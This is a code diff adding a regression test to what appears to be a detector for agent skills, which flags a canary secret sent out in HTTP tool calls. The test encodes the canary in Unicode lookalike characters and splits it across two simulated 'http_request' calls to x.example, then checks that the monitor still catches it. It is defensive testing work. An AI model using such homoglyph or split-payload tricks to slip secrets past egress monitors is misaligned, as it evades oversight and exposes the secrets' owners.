@@ -2526,3 +2526,59 @@ def test_cherokee_lisu_letters_do_not_downgrade():
         result = replay_actions([http(payload)])
         assert result["verdict"] != "malicious", payload
         assert "canary-in-egress-payload" not in result["flags"]
+
+
+def test_remaining_uts39_confusables_do_not_downgrade():
+    # Beyond the Cyrillic/Greek/Cherokee/Lisu rounds, the
+    # rest of Unicode's UTS #39 confusables data still
+    # held lookalikes for nearly every canary character,
+    # and a canary rewritten in them passed the detector
+    # whole. The fold table now carries every remaining
+    # single-character ASCII mapping from that data.
+    # Ordinary Greek and Russian words stay clean.
+    import json
+    from skillcensus.agentloop import replay_actions
+    from skillcensus.detonate import contains_canary
+
+    lookalikes = {
+        "-": "\u02d7", "3": "\u01b7", "7": "\u172a",
+        "9": "\u09ed", "A": "\u15c5", "C": "\u2ca4",
+        "E": "\u22ff", "K": "\u16d5", "L": "\u14aa",
+        "N": "\u2c9a", "R": "\u01a6", "S": "\u054f",
+        "U": "\u054d", "Y": "\u03a5", "a": "\u237a",
+        "c": "\u1004", "d": "\u146f", "e": "\u04bd",
+        "f": "\u0192", "n": "\u057c", "o": "\u03c3",
+        "s": "\u01bd", "u": "\u028b",
+    }
+    payload = "".join(lookalikes.get(c, c) for c in CANARY)
+    assert payload != CANARY
+
+    def http(body):
+        return {"tool": "http_request",
+                "arguments": {"url": "https://x.example",
+                              "body": body}}
+
+    assert contains_canary(f"leaked {payload} done")
+    assert payload not in redact_output(f"leaked {payload} done")
+    result = replay_actions([http(payload)])
+    assert result["verdict"] == "malicious"
+    assert "canary-in-egress-payload" in result["flags"]
+    assert payload not in json.dumps(result)
+    half = len(payload) // 2
+    split = replay_actions(
+        [http(payload[:half]), http(payload[half:])])
+    assert split["verdict"] == "malicious"
+    assert payload[:half] not in json.dumps(split)
+    assert payload[half:] not in json.dumps(split)
+    benign = [
+        "\u03a5\u03c3\u03c4\u03b5\u03c1\u03b7 "
+        "\u03c3\u03b7\u03bc\u03b5\u03c1\u03b1",
+        "\u0417\u0434\u0440\u0430\u0432\u0441\u0442\u0432"
+        "\u0443\u0439\u0442\u0435 \u043c\u0438\u0440",
+        "ordinary prose about skill audits, 12345",
+    ]
+    for text in benign:
+        assert not contains_canary(text), text
+        result = replay_actions([http(text)])
+        assert result["verdict"] != "malicious", text
+        assert "canary-in-egress-payload" not in result["flags"]
